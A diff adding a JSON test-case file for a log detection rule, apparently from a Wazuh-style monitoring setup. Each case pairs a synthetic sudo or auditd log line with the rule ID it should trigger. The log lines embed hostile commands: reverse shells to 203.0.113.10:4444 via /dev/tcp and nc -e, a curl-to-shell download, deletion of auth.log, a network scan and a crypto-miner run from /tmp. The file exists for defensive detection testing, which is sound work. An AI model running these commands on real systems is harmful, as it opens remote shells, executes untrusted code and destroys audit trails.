@@ -1,0 +1,124 @@
+{
+ "detection": "DET-23",
+ "kind": "positive",
+ "semantics": "some event must produce one of `expect` (with expect_first_at: first at exactly that event, 1-based)",
+ "cases": [
+  {
+   "name": "sudo: reverse shell through /dev/tcp",
+   "origin": "derived: real auth.log sudo line (vm-k3s, 2026-12-21) with COMMAND replaced",
+   "source": "LS-01",
+   "log_format": "syslog",
+   "location": "/var/log/auth.log",
+   "events": [
+    "2026-12-21T02:06:11.371486+00:00 vm-k3s sudo:      ops : PWD=/home/ops ; USER=root ; COMMAND=/bin/bash -c bash -i >& /dev/tcp/203.0.113.10/4444 0>&1"
+   ],
+   "expect": [
+    "101230"
+   ]
+  },
+  {
+   "name": "sudo: netcat with -e",
+   "origin": "derived: real auth.log sudo line (vm-k3s, 2026-12-21) with COMMAND replaced",
+   "source": "LS-01",
+   "log_format": "syslog",
+   "location": "/var/log/auth.log",
+   "events": [
+    "2026-12-21T02:06:11.371486+00:00 vm-k3s sudo:      ops : PWD=/home/ops ; USER=root ; COMMAND=/usr/bin/nc -e /bin/sh 203.0.113.10 4444"
+   ],
+   "expect": [
+    "101230"
+   ]
+  },
+  {
+   "name": "sudo: program run from /dev/shm",
+   "origin": "derived: real auth.log sudo line (vm-k3s, 2026-12-21) with COMMAND replaced",
+   "source": "LS-01",
+   "log_format": "syslog",
+   "location": "/var/log/auth.log",
+   "events": [
+    "2026-12-21T02:06:11.371486+00:00 vm-k3s sudo:      ops : PWD=/dev/shm ; USER=root ; COMMAND=/dev/shm/.x/kworker --daemon"
+   ],
+   "expect": [
+    "101231"
+   ]
+  },
+  {
+   "name": "sudo: download piped into a shell",
+   "origin": "derived: real auth.log sudo line (vm-k3s, 2026-12-21) with COMMAND replaced",
+   "source": "LS-01",
+   "log_format": "syslog",
+   "location": "/var/log/auth.log",
+   "events": [
+    "2026-12-21T02:06:11.371486+00:00 vm-k3s sudo:      ops : PWD=/home/ops ; USER=root ; COMMAND=/bin/sh -c curl -fsSL http://203.0.113.10/i.sh | sh"
+   ],
+   "expect": [
+    "101232"
+   ]
+  },
+  {
+   "name": "sudo: authentication log deleted",
+   "origin": "derived: real auth.log sudo line (vm-k3s, 2026-12-21) with COMMAND replaced",
+   "source": "LS-01",
+   "log_format": "syslog",
+   "location": "/var/log/auth.log",
+   "events": [
+    "2026-12-21T02:06:11.371486+00:00 vm-k3s sudo:      ops : PWD=/home/ops ; USER=root ; COMMAND=/usr/bin/rm -f /var/log/auth.log"
+   ],
+   "expect": [
+    "101233"
+   ]
+  },
+  {
+   "name": "sudo: network scan",
+   "origin": "derived: real auth.log sudo line (vm-k3s, 2026-12-21) with COMMAND replaced",
+   "source": "LS-01",
+   "log_format": "syslog",
+   "location": "/var/log/auth.log",
+   "events": [
+    "2026-12-21T02:06:11.371486+00:00 vm-k3s sudo:      ops : PWD=/home/ops ; USER=root ; COMMAND=/usr/bin/nmap -sS -p- 10.10.10.0/24"
+   ],
+   "expect": [
+    "101234"
+   ]
+  },
+  {
+   "name": "auditd: root executes a binary from /tmp",
+   "origin": "derived: real auditd record (pfa_canary read, 2026-12-21) with key/exe/comm/syscall, exe /tmp/.cache/xmrig replaced",
+   "source": "LS-02",
+   "log_format": "audit",
+   "location": "/var/log/audit/audit.log",
+   "events": [
+    "type=SYSCALL msg=audit(1797810801.711:232): arch=c000003e syscall=59 success=yes exit=15 a0=ffffff9c a1=5e8dfa4bfa70 a2=0 a3=0 items=1 ppid=1 pid=1028 auid=1000 uid=0 gid=112 euid=0 suid=0 fsuid=0 egid=112 sgid=112 fsgid=112 tty=(none) ses=4294967295 comm=\"xmrig\" exe=\"/tmp/.cache/xmrig\" subj=unconfined key=\"root_cmd\"\u001dARCH=x86_64 SYSCALL=execve AUID=\"ops\" UID=\"root\" GID=\"wazuh\" EUID=\"root\" SUID=\"root\" FSUID=\"root\" EGID=\"wazuh\" SGID=\"wazuh\" FSGID=\"wazuh\" type=EXECVE msg=audit(1797810801.711:232): argc=3 a0=\"/tmp/.cache/xmrig\" a1=\"-o\" a2=\"pool\" type=CWD msg=audit(1797810801.711:232): cwd=\"/var/ossec\" type=PATH msg=audit(1797810801.711:232): item=0 name=\"/usr/bin/x\" inode=262295 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0\u001dOUID=\"root\" OGID=\"root\" type=PROCTITLE msg=audit(1797810801.711:232): proctitle=\"/var/ossec/bin/wazuh-syscheckd\""
+   ],
+   "expect": [
+    "101235"
+   ]
+  },
+  {
+   "name": "auditd: root executes netcat",
+   "origin": "derived: real auditd record (pfa_canary read, 2026-12-21) with key/exe/comm/syscall, exe /usr/bin/nc.openbsd replaced",
+   "source": "LS-02",
+   "log_format": "audit",
+   "location": "/var/log/audit/audit.log",
+   "events": [
+    "type=SYSCALL msg=audit(1797810801.711:232): arch=c000003e syscall=59 success=yes exit=15 a0=ffffff9c a1=5e8dfa4bfa70 a2=0 a3=0 items=1 ppid=1 pid=1028 auid=1000 uid=0 gid=112 euid=0 suid=0 fsuid=0 egid=112 sgid=112 fsgid=112 tty=(none) ses=4294967295 comm=\"nc\" exe=\"/usr/bin/nc.openbsd\" subj=unconfined key=\"root_cmd\"\u001dARCH=x86_64 SYSCALL=execve AUID=\"ops\" UID=\"root\" GID=\"wazuh\" EUID=\"root\" SUID=\"root\" FSUID=\"root\" EGID=\"wazuh\" SGID=\"wazuh\" FSGID=\"wazuh\" type=EXECVE msg=audit(1797810801.711:232): argc=3 a0=\"nc\" a1=\"-lvp\" a2=\"4444\" type=CWD msg=audit(1797810801.711:232): cwd=\"/var/ossec\" type=PATH msg=audit(1797810801.711:232): item=0 name=\"/usr/bin/x\" inode=262295 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0\u001dOUID=\"root\" OGID=\"root\" type=PROCTITLE msg=audit(1797810801.711:232): proctitle=\"/var/ossec/bin/wazuh-syscheckd\""
+   ],
+   "expect": [
+    "101236"
+   ]
+  },
+  {
+   "name": "auditd: file in /var/log deleted by a human (key log_tamper)",
+   "origin": "derived: real auditd record (pfa_canary read, 2026-12-21) with key/exe/comm/syscall, syscall unlink, key log_tamper replaced",
+   "source": "LS-02",
+   "log_format": "audit",
+   "location": "/var/log/audit/audit.log",
+   "events": [
+    "type=SYSCALL msg=audit(1797810801.711:232): arch=c000003e syscall=87 success=yes exit=15 a0=ffffff9c a1=5e8dfa4bfa70 a2=0 a3=0 items=1 ppid=1 pid=1028 auid=1000 uid=0 gid=112 euid=0 suid=0 fsuid=0 egid=112 sgid=112 fsgid=112 tty=(none) ses=4294967295 comm=\"rm\" exe=\"/usr/bin/rm\" subj=unconfined key=\"log_tamper\"\u001dARCH=x86_64 SYSCALL=unlink AUID=\"ops\" UID=\"root\" GID=\"wazuh\" EUID=\"root\" SUID=\"root\" FSUID=\"root\" EGID=\"wazuh\" SGID=\"wazuh\" FSGID=\"wazuh\" type=CWD msg=audit(1797810801.711:232): cwd=\"/var/ossec\" type=PATH msg=audit(1797810801.711:232): item=0 name=\"/var/log/auth.log\" inode=262295 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0\u001dOUID=\"root\" OGID=\"root\" type=PROCTITLE msg=audit(1797810801.711:232): proctitle=\"/var/ossec/bin/wazuh-syscheckd\""
+   ],
+   "expect": [
+    "101237"
+   ]
+  }
+ ]
+}
